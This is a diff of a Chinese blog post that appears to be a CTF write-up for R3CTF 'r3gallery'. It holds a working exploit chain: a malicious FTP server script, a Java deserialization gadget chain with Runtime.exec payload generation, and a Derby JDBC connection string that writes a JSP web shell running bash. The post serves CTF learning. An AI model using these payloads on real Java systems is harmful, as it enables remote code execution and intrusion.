@@ -1,39 +1,85 @@
 <!DOCTYPE html>
-<html lang="zh">
+<html lang="zh-CN">
 <head>
     <meta charset="UTF-8">
     <meta http-equiv="X-UA-Compatible" content="IE=edge">
     <meta name="renderer" content="webkit">
-    <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no">
+    <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5">
     <meta name="google-site-verification" content="TZE0rZyIqLl10trYu3BWBWa1Vmz6HFwhb2OcNEK4u-s" />
-     <link rel="shortcut icon" href= /img/favicon1.ico >
-    <title>
-        Squirt1e&#39;s blog
-    </title>
-    <meta name="description" content= 欢迎访问！ >
-    <meta name="keywords" content= Blog,Squirt1e >
-    
-<link rel="stylesheet" href="/libs/highlight/styles/monokai-sublime.css">
-
+    <link rel="shortcut icon" href="/img/favicon1.ico">
+    <title>R3CTF r3gallery 题解 | Squirt1e&#39;s blog</title>
+    <meta name="description" content="欢迎访问！">
+    <meta name="keywords" content="Blog,Squirt1e">
+    <script>
+      (function () {
+        try {
+          var saved = localStorage.getItem('style');
+          var def = 'black';
+          if ((saved || def) === 'white') {
+            document.documentElement.classList.add('light-mode');
+          }
+        } catch (e) {}
+      })();
+    </script>
     
 <link rel="stylesheet" href="/libs/font-awesome/css/font-awesome.min.css">
 
     
+<link rel="stylesheet" href="/css/prism-tomorrow.css">
+
+    
+<link rel="stylesheet" href="/css/prism-line-numbers.css">
+
+    
 <link rel="stylesheet" href="/css/style.css">
 
-<meta name="generator" content="Hexo 6.3.0"><link rel="stylesheet" href="/css/prism-tomorrow.css" type="text/css">
-<link rel="stylesheet" href="/css/prism-line-numbers.css" type="text/css"></head>
+<meta name="generator" content="Hexo 7.3.0"></head>
+
 <body id="bodyx">
-    <div class="hd posts">
-    <a href="/index.html"><i class="fa fa-home
- replay-btn" aria-hidden="true"></i></a>
-    <div class="post-title">
-        <p>
-            R3CTF r3gallery 题解
-        </p>
-        <hr>
+    
+    <div id="reading-progress" aria-hidden="true"></div>
+    
+    <main class="site-main">
+        <div class="hd posts">
+    <div class="post-topbar">
+        <a href="/" class="replay-btn" title="返回首页" aria-label="返回首页">
+            <i class="fa fa-home" aria-hidden="true"></i>
+        </a>
     </div>
-    <div class="post-content">
+
+    <header class="post-title">
+        <h1>R3CTF r3gallery 题解</h1>
+        
+        <div class="post-meta">
+            <span class="meta-item">
+                <i class="fa fa-calendar-o" aria-hidden="true"></i>
+                <time datetime="2024-06-24T04:00:00.000Z">2024-06-24</time>
+            </span>
+            
+                <span class="meta-sep">·</span>
+                <span class="meta-item meta-cats">
+                    <i class="fa fa-folder-o" aria-hidden="true"></i>
+                    
+                        <a class="meta-pill" href="/categories/CTF/">CTF</a>
+                    
+                </span>
+            
+            
+                <span class="meta-sep">·</span>
+                <span class="meta-item meta-tags">
+                    
+                        <a class="meta-tag" href="/tags/Java%E5%AE%89%E5%85%A8/">#Java安全</a>
+                    
+                        <a class="meta-tag" href="/tags/WP/">#WP</a>
+                    
+                </span>
+            
+        </div>
+        
+        <hr>
+    </header>
+
+    <article class="post-content">
         <p>本题考点如下：</p>
 <ol>
 <li><code>canonicalPath</code>路径穿越、<code>file://</code>前缀<code>ftp</code>协议利用</li>
@@ -41,17 +87,17 @@
 <li><code>derby-client jdbc</code>任意文件写入</li>
 </ol>
 <p>比赛的时候卡在一个很蠢的问题上-.-有点可惜。</p>
-<h4 id="canonicalPath路径穿越、file-x2F-x2F-前缀ftp协议利用"><a href="#canonicalPath路径穿越、file-x2F-x2F-前缀ftp协议利用" class="headerlink" title="canonicalPath路径穿越、file:&#x2F;&#x2F;前缀ftp协议利用"></a>canonicalPath路径穿越、file:&#x2F;&#x2F;前缀ftp协议利用</h4><p><code>/api/decompress</code>接口会读一个指定的文件，不过有<code>file:///heavy_images/</code>前缀限制。读完文件内容后会走原生反序列化。</p>
-<pre class="line-numbers language-Java"><code class="language-Java">String processedPath = PathUtils.canonicalPath("file:///heavy_images/" + path);
-if (processedPath == null || !processedPath.startsWith("file://")) {
-    return "Invalid".getBytes(StandardCharsets.UTF_8);
-}
-FileUrlResource fileUrlResource = new FileUrlResource(new URL(processedPath));
-ByteArrayInputStream byteArrayInputStream = new ByteArrayInputStream(fileUrlResource.getInputStream().readAllBytes());
-InputStream is = new GZIPInputStream(byteArrayInputStream);
-ObjectInputStream sois = new ObjectInputStream(is);
-ImageBean image = (ImageBean)sois.readObject();
-<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<h4 id="canonicalPath路径穿越、file-前缀ftp协议利用"><a href="#canonicalPath路径穿越、file-前缀ftp协议利用" class="headerlink" title="canonicalPath路径穿越、file:&#x2F;&#x2F;前缀ftp协议利用"></a>canonicalPath路径穿越、file:&#x2F;&#x2F;前缀ftp协议利用</h4><p><code>/api/decompress</code>接口会读一个指定的文件，不过有<code>file:///heavy_images/</code>前缀限制。读完文件内容后会走原生反序列化。</p>
+<pre class="line-numbers language-Java" data-language="Java"><code class="language-Java">String processedPath &#x3D; PathUtils.canonicalPath(&quot;file:&#x2F;&#x2F;&#x2F;heavy_images&#x2F;&quot; + path);
+if (processedPath &#x3D;&#x3D; null || !processedPath.startsWith(&quot;file:&#x2F;&#x2F;&quot;)) &#123;
+    return &quot;Invalid&quot;.getBytes(StandardCharsets.UTF_8);
+&#125;
+FileUrlResource fileUrlResource &#x3D; new FileUrlResource(new URL(processedPath));
+ByteArrayInputStream byteArrayInputStream &#x3D; new ByteArrayInputStream(fileUrlResource.getInputStream().readAllBytes());
+InputStream is &#x3D; new GZIPInputStream(byteArrayInputStream);
+ObjectInputStream sois &#x3D; new ObjectInputStream(is);
+ImageBean image &#x3D; (ImageBean)sois.readObject();<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+
 <p>思路一是利用<code>tomcat</code>缓存临时上传文件的特性，通过一边上传文件一边竞争<code>fd</code>就可以反序列化我们指定的内容，该方法成功率不高且不太优雅。</p>
 <p>这里通过<code>new URL</code>读取<code>file://</code>前缀还有另外一种解法，其实<code>java</code>的<code>file</code>协议可以打<code>ftp</code>利用。跟一下<code>getInputStream</code>调用，<code>openConnection</code>这里会取<code>host</code>。</p>
 <p>热知识：<code>file</code>协议是支持<code>host</code>的，如<code>file://127.0.0.1/etc/passwd</code>。</p>
@@ -62,57 +108,57 @@ ImageBean image = (ImageBean)sois.readObject();
 <p><img src="https://squirt1e.oss-cn-beijing.aliyuncs.com/blog/image-20240621003013075.png" alt="image-20240621003013075"></p>
 <p>PS：不能完全相信<code>JD-GUI</code>的反编译结果，只能说和<code>fernflower</code>各有千秋吧。比赛的时候用<code>JD-GUI</code>反编译出来的<code>canonicalPath</code>逻辑居然和原版是不一样的，导致根本没有<code>normalize</code>路径。</p>
 <p>既然可以将<code>processedPath</code>修改为<code>file://127.0.0.1/xxx</code>的形式，那么写一个恶意<code>ftp server</code>:</p>
-<pre class="line-numbers language-Python"><code class="language-Python">import socket
-s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-s.bind(('0.0.0.0', 21))
+<pre class="line-numbers language-Python" data-language="Python"><code class="language-Python">import socket
+s &#x3D; socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+s.bind((&#39;0.0.0.0&#39;, 21))
 s.listen(1)
-conn, addr = s.accept()
+conn, addr &#x3D; s.accept()
 
-conn.send(b'220 welcome\n')
+conn.send(b&#39;220 welcome\n&#39;)
 print(conn.recv(1024))
-conn.send(b'331 Please specify the password.\n')
+conn.send(b&#39;331 Please specify the password.\n&#39;)
 print(conn.recv(1024))
-conn.send(b'230 Login successful.\n')
+conn.send(b&#39;230 Login successful.\n&#39;)
 print(conn.recv(1024))
-conn.send(b'200 /etc/passwd\n')
+conn.send(b&#39;200 &#x2F;etc&#x2F;passwd\n&#39;)
 print(conn.recv(1024))
-conn.send(b'1 to Passive.\n')
+conn.send(b&#39;1 to Passive.\n&#39;)
 print(conn.recv(1024))
 # linux
-# conn.send(b'227 Entering Extended Passive Mode (127.0.0.1,0,900)\n')
+# conn.send(b&#39;227 Entering Extended Passive Mode (127.0.0.1,0,900)\n&#39;)
 # windows
-conn.send(b'227 Entering Extended Passive Mode (127,0,0,1,0,900)\n')
+conn.send(b&#39;227 Entering Extended Passive Mode (127,0,0,1,0,900)\n&#39;)
 print(conn.recv(1024))
 
-conn.send(b'221 Goodbye.\n')
+conn.send(b&#39;221 Goodbye.\n&#39;)
 print(conn.recv(1024))
-conn.close()
-<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+conn.close()<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+
 <p>被动模式：</p>
-<pre class="line-numbers language-Python"><code class="language-Python">import socket
+<pre class="line-numbers language-Python" data-language="Python"><code class="language-Python">import socket
 import base64
-s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-s.bind(('0.0.0.0', 900))
+s &#x3D; socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+s.bind((&#39;0.0.0.0&#39;, 900))
 s.listen(1)
 
-evil_based_string = "MQ=="
-evil_bytes = base64.b64decode(evil_based_string)
+evil_based_string &#x3D; &quot;MQ&#x3D;&#x3D;&quot;
+evil_bytes &#x3D; base64.b64decode(evil_based_string)
 
-conn, addr = s.accept()
-conn.send(evil_bytes+b'\n')
-print("ok")
-conn.close()
-<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+conn, addr &#x3D; s.accept()
+conn.send(evil_bytes+b&#39;\n&#39;)
+print(&quot;ok&quot;)
+conn.close()<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+
 <p>至此，完成了通过<code>ftp</code>协议加载任意反序列化内容。</p>
 <h4 id="反序列化触发getConnection"><a href="#反序列化触发getConnection" class="headerlink" title="反序列化触发getConnection"></a>反序列化触发getConnection</h4><p>反编译题目给出的<code>war</code>包可知远程为<code>jdk15</code>，而题目又提供了一个<code>getConnection</code>，结合<code>derby</code>依赖应该是打<code>derby jdbc</code>攻击。</p>
-<pre class="line-numbers language-Java"><code class="language-Java">/*    */   public Connection getConnection() throws SQLException {
-/*  9 */     DriverManager.getConnection(this.conStr);
-/* 10 */     return null;
-/*    */   }
-<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span></span></code></pre>
+<pre class="line-numbers language-Java" data-language="Java"><code class="language-Java">&#x2F;*    *&#x2F;   public Connection getConnection() throws SQLException &#123;
+&#x2F;*  9 *&#x2F;     DriverManager.getConnection(this.conStr);
+&#x2F;* 10 *&#x2F;     return null;
+&#x2F;*    *&#x2F;   &#125;<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span></span></code></pre>
+
 <p>观察到<code>PendingDataSource</code>接口类只有一个<code>getConnection</code>方法，因此可以通过<code>JdkDynamicAopProxy</code>封装<code>POJONODE</code>进而稳定触发<code>getConnection</code>方法。</p>
 <p>整条链子：<code>XString--&gt;POJONODE#toString--&gt;CustomDataSource#getConnection--&gt;deby jdbc attack</code>。</p>
-<pre class="line-numbers language-Java"><code class="language-Java">package com.galery.art.tools;
+<pre class="line-numbers language-Java" data-language="Java"><code class="language-Java">package com.galery.art.tools;
 import com.fasterxml.jackson.databind.node.POJONode;
 import com.sun.org.apache.xalan.internal.xsltc.runtime.AbstractTranslet;
 import com.sun.org.apache.xalan.internal.xsltc.trax.TemplatesImpl;
@@ -127,122 +173,122 @@ import java.lang.reflect.*;
 import java.util.HashMap;
 import java.util.zip.GZIPOutputStream;
 
-public class r3a {
+public class r3a &#123;
 
-    //BadAttributeValueExpException.toString -> POJONode -> getter -> TemplatesImpl
-    public static void main(String[] args) throws Exception {
-//        final Object template = GadgetUtils.createTemplatesImpl(SpringBootMemoryShellOfController.class);
+    &#x2F;&#x2F;BadAttributeValueExpException.toString -&gt; POJONode -&gt; getter -&gt; TemplatesImpl
+    public static void main(String[] args) throws Exception &#123;
+&#x2F;&#x2F;        final Object template &#x3D; GadgetUtils.createTemplatesImpl(SpringBootMemoryShellOfController.class);
 
-//        final Object template = GadgetUtils.templatesImplLocalWindows();
-        CtClass ctClass = ClassPool.getDefault().get("com.fasterxml.jackson.databind.node.BaseJsonNode");
-        CtMethod writeReplace = ctClass.getDeclaredMethod("writeReplace");
+&#x2F;&#x2F;        final Object template &#x3D; GadgetUtils.templatesImplLocalWindows();
+        CtClass ctClass &#x3D; ClassPool.getDefault().get(&quot;com.fasterxml.jackson.databind.node.BaseJsonNode&quot;);
+        CtMethod writeReplace &#x3D; ctClass.getDeclaredMethod(&quot;writeReplace&quot;);
         ctClass.removeMethod(writeReplace);
-        // 将修改后的CtClass加载至当前线程的上下文类加载器中
+        &#x2F;&#x2F; 将修改后的CtClass加载至当前线程的上下文类加载器中
         ctClass.toClass();
 
-        POJONode node = new POJONode(makeTemplatesImplAopProxy());
-        Object o = xString1(node);
+        POJONode node &#x3D; new POJONode(makeTemplatesImplAopProxy());
+        Object o &#x3D; xString1(node);
         serialize(o);
-    }
+    &#125;
 
-    public static String serialize(final Object obj) throws IOException {
-        FileOutputStream fileOutputStream = new FileOutputStream("squirt1e.ser");
+    public static String serialize(final Object obj) throws IOException &#123;
+        FileOutputStream fileOutputStream &#x3D; new FileOutputStream(&quot;squirt1e.ser&quot;);
         serialize(obj,fileOutputStream);
         fileOutputStream.close();
-        return "test1.ser";
-    }
-    public static void serialize(final Object obj, final OutputStream out) throws IOException {
+        return &quot;test1.ser&quot;;
+    &#125;
+    public static void serialize(final Object obj, final OutputStream out) throws IOException &#123;
 
-        GZIPOutputStream gzipOutputStream = new GZIPOutputStream(out);
-        ObjectOutputStream objectOutputStream = new ObjectOutputStream(gzipOutputStream);
+        GZIPOutputStream gzipOutputStream &#x3D; new GZIPOutputStream(out);
+        ObjectOutputStream objectOutputStream &#x3D; new ObjectOutputStream(gzipOutputStream);
         objectOutputStream.writeObject(obj);
         objectOutputStream.flush();
         gzipOutputStream.finish();
 
-    }
-    public static Object xString1(Object node) throws Exception {
-        XString xString = new XString("Squirt1e");
-        HashMap map1 = new HashMap();
-        HashMap map2 = new HashMap();
-        map1.put("yy",node);
-        map1.put("zZ",xString);
-        map2.put("yy",xString);
-        map2.put("zZ",node);
+    &#125;
+    public static Object xString1(Object node) throws Exception &#123;
+        XString xString &#x3D; new XString(&quot;Squirt1e&quot;);
+        HashMap map1 &#x3D; new HashMap();
+        HashMap map2 &#x3D; new HashMap();
+        map1.put(&quot;yy&quot;,node);
+        map1.put(&quot;zZ&quot;,xString);
+        map2.put(&quot;yy&quot;,xString);
+        map2.put(&quot;zZ&quot;,node);
 
-        Object o = makeMap(map1,map2);
+        Object o &#x3D; makeMap(map1,map2);
         return o;
-    }
+    &#125;
 
-    public static HashMap makeMap (Object v1, Object v2 ) throws Exception{
-        HashMap s = new HashMap();
-        setFieldValue(s, "size", 2);
+    public static HashMap makeMap (Object v1, Object v2 ) throws Exception&#123;
+        HashMap s &#x3D; new HashMap();
+        setFieldValue(s, &quot;size&quot;, 2);
         Class nodeC;
-        try {
-            nodeC = Class.forName("java.util.HashMap$Node");
-        }
-        catch ( ClassNotFoundException e ) {
-            nodeC = Class.forName("java.util.HashMap$Entry");
-        }
-        Constructor nodeCons = nodeC.getDeclaredConstructor(int.class, Object.class, Object.class, nodeC);
+        try &#123;
+            nodeC &#x3D; Class.forName(&quot;java.util.HashMap$Node&quot;);
+        &#125;
+        catch ( ClassNotFoundException e ) &#123;
+            nodeC &#x3D; Class.forName(&quot;java.util.HashMap$Entry&quot;);
+        &#125;
+        Constructor nodeCons &#x3D; nodeC.getDeclaredConstructor(int.class, Object.class, Object.class, nodeC);
         nodeCons.setAccessible(true);
 
-        Object tbl = Array.newInstance(nodeC, 2);
+        Object tbl &#x3D; Array.newInstance(nodeC, 2);
         Array.set(tbl, 0, nodeCons.newInstance(0, v1, v1, null));
         Array.set(tbl, 1, nodeCons.newInstance(0, v2, v2, null));
-        setFieldValue(s, "table", tbl);
+        setFieldValue(s, &quot;table&quot;, tbl);
         return s;
-    }
-    public static void setFieldValue(Object obj1,String str,Object obj2) throws NoSuchFieldException, IllegalAccessException {
-        Field field2 = obj1.getClass().getDeclaredField(str);//获取PriorityQueue的comparator字段
-        field2.setAccessible(true);//暴力反射
-        field2.set(obj1, obj2);//设置queue的comparator字段值为comparator
-    }
+    &#125;
+    public static void setFieldValue(Object obj1,String str,Object obj2) throws NoSuchFieldException, IllegalAccessException &#123;
+        Field field2 &#x3D; obj1.getClass().getDeclaredField(str);&#x2F;&#x2F;获取PriorityQueue的comparator字段
+        field2.setAccessible(true);&#x2F;&#x2F;暴力反射
+        field2.set(obj1, obj2);&#x2F;&#x2F;设置queue的comparator字段值为comparator
+    &#125;
 
-    public static Object makeTemplatesImplAopProxy() throws Exception {
-        AdvisedSupport advisedSupport = new AdvisedSupport();
-        CustomDataSource customDataSource = new CustomDataSource();
-        setFieldValue(customDataSource,"conStr","jdbc:derby://xxx");
+    public static Object makeTemplatesImplAopProxy() throws Exception &#123;
+        AdvisedSupport advisedSupport &#x3D; new AdvisedSupport();
+        CustomDataSource customDataSource &#x3D; new CustomDataSource();
+        setFieldValue(customDataSource,&quot;conStr&quot;,&quot;jdbc:derby:&#x2F;&#x2F;xxx&quot;);
 
         advisedSupport.setTarget(customDataSource);
-        Constructor constructor = Class.forName("org.springframework.aop.framework.JdkDynamicAopProxy").getConstructor(AdvisedSupport.class);
+        Constructor constructor &#x3D; Class.forName(&quot;org.springframework.aop.framework.JdkDynamicAopProxy&quot;).getConstructor(AdvisedSupport.class);
         constructor.setAccessible(true);
-        InvocationHandler handler = (InvocationHandler) constructor.newInstance(advisedSupport);
-        Object proxy = Proxy.newProxyInstance(ClassLoader.getSystemClassLoader(), new Class[]{PendingDataSource.class}, handler);
+        InvocationHandler handler &#x3D; (InvocationHandler) constructor.newInstance(advisedSupport);
+        Object proxy &#x3D; Proxy.newProxyInstance(ClassLoader.getSystemClassLoader(), new Class[]&#123;PendingDataSource.class&#125;, handler);
         return proxy;
-    }
+    &#125;
 
 
-    public static TemplatesImpl getTemplatesImpl(String cmd) throws NotFoundException, CannotCompileException, IOException, NoSuchFieldException, InstantiationException, IllegalAccessException {
-        String cm = "new String[]{\"/bin/bash\",\"-c\",\""+cmd+"\"}";
+    public static TemplatesImpl getTemplatesImpl(String cmd) throws NotFoundException, CannotCompileException, IOException, NoSuchFieldException, InstantiationException, IllegalAccessException &#123;
+        String cm &#x3D; &quot;new String[]&#123;\&quot;&#x2F;bin&#x2F;bash\&quot;,\&quot;-c\&quot;,\&quot;&quot;+cmd+&quot;\&quot;&#125;&quot;;
         return createTemplatesImpl(cm);
-    }
+    &#125;
 
-    public static TemplatesImpl createTemplatesImpl(String cmd)throws CannotCompileException, NotFoundException, IOException, InstantiationException, IllegalAccessException, NoSuchFieldException{
-        ClassPool pool = ClassPool.getDefault();
+    public static TemplatesImpl createTemplatesImpl(String cmd)throws CannotCompileException, NotFoundException, IOException, InstantiationException, IllegalAccessException, NoSuchFieldException&#123;
+        ClassPool pool &#x3D; ClassPool.getDefault();
         pool.insertClassPath(new ClassClassPath(AbstractTranslet.class));
-        CtClass cc = pool.makeClass("SOTA");
-        //本机测试
-        if(cmd.contains("calc")){
-            cc.makeClassInitializer().insertBefore("java.lang.Runtime.getRuntime().exec(\"calc\");");
-        }else {
-            cc.makeClassInitializer().insertBefore("java.lang.Runtime.getRuntime().exec("+cmd+");");
-        }
-//        System.out.println("java.lang.Runtime.getRuntime().exec("+cmd+");");
+        CtClass cc &#x3D; pool.makeClass(&quot;SOTA&quot;);
+        &#x2F;&#x2F;本机测试
+        if(cmd.contains(&quot;calc&quot;))&#123;
+            cc.makeClassInitializer().insertBefore(&quot;java.lang.Runtime.getRuntime().exec(\&quot;calc\&quot;);&quot;);
+        &#125;else &#123;
+            cc.makeClassInitializer().insertBefore(&quot;java.lang.Runtime.getRuntime().exec(&quot;+cmd+&quot;);&quot;);
+        &#125;
+&#x2F;&#x2F;        System.out.println(&quot;java.lang.Runtime.getRuntime().exec(&quot;+cmd+&quot;);&quot;);
         cc.setSuperclass(pool.get(AbstractTranslet.class.getName()));
         cc.writeFile();
-        byte[] classBytes = cc.toBytecode();
-        byte[][] targetByteCodes = new byte[][]{classBytes};
+        byte[] classBytes &#x3D; cc.toBytecode();
+        byte[][] targetByteCodes &#x3D; new byte[][]&#123;classBytes&#125;;
 
-        //补充实例化新建类所需的条件
-        TemplatesImpl templates = TemplatesImpl.class.newInstance();
-        setFieldValue(templates, "_bytecodes", targetByteCodes);
-        setFieldValue(templates, "_name", "Squirtle");
-        setFieldValue(templates,"_class",null);
-        setFieldValue(templates, "_tfactory", new TransformerFactoryImpl());
+        &#x2F;&#x2F;补充实例化新建类所需的条件
+        TemplatesImpl templates &#x3D; TemplatesImpl.class.newInstance();
+        setFieldValue(templates, &quot;_bytecodes&quot;, targetByteCodes);
+        setFieldValue(templates, &quot;_name&quot;, &quot;Squirtle&quot;);
+        setFieldValue(templates,&quot;_class&quot;,null);
+        setFieldValue(templates, &quot;_tfactory&quot;, new TransformerFactoryImpl());
         return templates;
-    }
-}
-<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+    &#125;
+&#125;<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+
 <p>触发<code>getConnection</code>：</p>
 <p><img src="https://squirt1e.oss-cn-beijing.aliyuncs.com/blog/image-20240621003030537.png" alt="image-20240621003030537"></p>
 <p>链子倒是好写，但题目依赖提供的<code>derby-client</code>从未见过，网上传的<code>derby jdbc</code>反序列化没有太多用处，因为题目本身就是个无限制的反序列化。</p>
@@ -273,68 +319,78 @@ public class r3a {
 <p>观察到<code>traceLevel</code>为32时会写入<code>properties</code>，因此<code>content</code>也是完全可控的。</p>
 <p><img src="https://squirt1e.oss-cn-beijing.aliyuncs.com/blog/image-20240621003531338.png" alt="image-20240621003531338"></p>
 <p>将jdbc连接串改为如下形式：</p>
-<pre class="line-numbers language-Java"><code class="language-Java">jdbc:derby://127.0.0.1:0/tmp/myderby;create=true;traceLevel=32;traceFile=E://ctf/squirt1e.jsp;pwned=<%out.write(new java.io.BufferedReader(new java.io.InputStreamReader(Runtime.getRuntime().exec(new String[]{\"/bin/bash\", \"-c\", \"whoami\"}).getInputStream())).readLine())\\u003b%>
-<span aria-hidden="true" class="line-numbers-rows"><span></span></span></code></pre>
+<pre class="line-numbers language-Java" data-language="Java"><code class="language-Java">jdbc:derby:&#x2F;&#x2F;127.0.0.1:0&#x2F;tmp&#x2F;myderby;create&#x3D;true;traceLevel&#x3D;32;traceFile&#x3D;E:&#x2F;&#x2F;ctf&#x2F;squirt1e.jsp;pwned&#x3D;&lt;%out.write(new java.io.BufferedReader(new java.io.InputStreamReader(Runtime.getRuntime().exec(new String[]&#123;\&quot;&#x2F;bin&#x2F;bash\&quot;, \&quot;-c\&quot;, \&quot;whoami\&quot;&#125;).getInputStream())).readLine())\\u003b%&gt;<span aria-hidden="true" class="line-numbers-rows"><span></span></span></code></pre>
+
 <p>成功写入<code>jsp</code>。另外题目还有<code>thymeleaf</code>，覆盖<code>thymeleaf</code>打模版注入应该也可以。</p>
 <p><img src="https://squirt1e.oss-cn-beijing.aliyuncs.com/blog/image-20240621003550783.png" alt="image-20240621003550783"></p>
 
+    </article>
+
+    
+    <nav class="post-nav" aria-label="文章导航">
+        <div class="post-nav-item post-nav-prev">
+            
+                <a href="/2024/11/08/fastjson-1.2.80-springboot-xin-lian/">
+                    <span class="post-nav-label">← 上一篇</span>
+                    <span class="post-nav-title">fastjson 1.2.80 SpringBoot 新链</span>
+                </a>
+            
+        </div>
+        <div class="post-nav-item post-nav-next">
+            
+                <a href="/2024/05/29/ldap-ti-jie/">
+                    <span class="post-nav-label">下一篇 →</span>
+                    <span class="post-nav-title">从ezldap看受限的高版本jdk环境下jndi攻击之ldap利用思路</span>
+                </a>
+            
+        </div>
+    </nav>
+    
+
+    
+</div>
+
+    </main>
+    <footer class="footer" id="footer">
+    <p class="footer-copy">
+        版权所有 © 2020 - 2026
+        <span class="footer-sep">|</span>
+        作者: Squirt1e
+        <span class="footer-sep">|</span>
+        主题 By <a class="theme-author" target="_blank" rel="noopener noreferrer" href="https://github.com/Xunzhuo/hexo-theme-coder">Coder</a>
+    </p>
+    <div class="footer-meta">
+        
+            <script async src="//busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js"></script>
+            <span id="busuanzi_container_site_pv">本站浏览总访问量: <span id="busuanzi_value_site_pv">-</span></span>
+            <span class="post-meta-divider">|</span>
+            <span id="busuanzi_container_site_uv">本站访问人数: <span id="busuanzi_value_site_uv">-</span></span>
+        
+        <label class="el-switch el-switch-blue el-switch-sm theme-toggle" title="切换深色 / 浅色模式">
+            <input type="checkbox" name="switch" id="update_style" aria-label="切换深色模式">
+            <span class="el-switch-style"></span>
+        </label>
     </div>
-
-    
-</div>
-    <div class="footer" id="footer">
-    <p><h4>版权所有 © 2020 | 作者: Squirt1e | 主题 By <a class="theme-author" target="_blank" rel="noopener" href="https://github.com/Xunzhuo/hexo-theme-coder" style="font-size:14px; color: #969696">Coder</a></h4>
-    
-        <script async src="//busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js"></script>
-        <span id="busuanzi_container_site_pv">本站浏览总访问量: <span id="busuanzi_value_site_pv"></span></span>
-        <span class="post-meta-divider">|</span>
-        <span id="busuanzi_container_site_uv">本站访问人数: <span id="busuanzi_value_site_uv"></span></span>
-    
-    <label class="el-switch el-switch-blue el-switch-sm" style="vertical-align: sub;">
-        <input type="checkbox" name="switch" id="update_style">
-        <span class="el-switch-style"></span>
-    </label>
-
-    <!--         <script type="text/javascript">
-    var cnzz_protocol = (("https:" == document.location.protocol) ? "https://" : "http://");
-    document.write(unescape("%3Cspan id='cnzz_stat_icon_1278548644'%3E%3C/span%3E%3Cscript src='" + cnzz_protocol + "v1.cnzz.com/stat.php%3Fid%3D1278548644%26show%3Dpic1' type='text/javascript'%3E%3C/script%3E"));
-    </script> -->
-</p>
-</div>
+</footer>
 
 <input type="hidden" id="web_style" value="black">
-<input type="hidden" id="valine_appid" value="">
-<input type="hidden" id="valine_appKey" value="">
+
+
 
 <script src="/libs/jquery.min.js"></script>
 
 
-<script src="/libs/highlight/highlight.pack.js"></script>
 
-<script src='//cdn.jsdelivr.net/npm/valine@1.3.10/dist/Valine.min.js'></script>
+<script src="/js/search.js"></script>
+
+
+
 
 <script src="/js/js.js"></script>
 
-<style type="text/css">
-.v * {
-color: #698fca;
-}
-.v .vlist .vcard .vhead .vsys {
-color: #3a3e4a;
-}
-.v .vlist .vcard .vh .vmeta .vat {
-color: #638fd5;
-}
-.v .vlist .vcard .vhead .vnick {
-color: #6ba1ff;
-}
-.v a {
-color: #8696b1;
-}
-.v .vlist .vcard .vhead .vnick:hover {
-color: #669bfc;
-}
-</style>
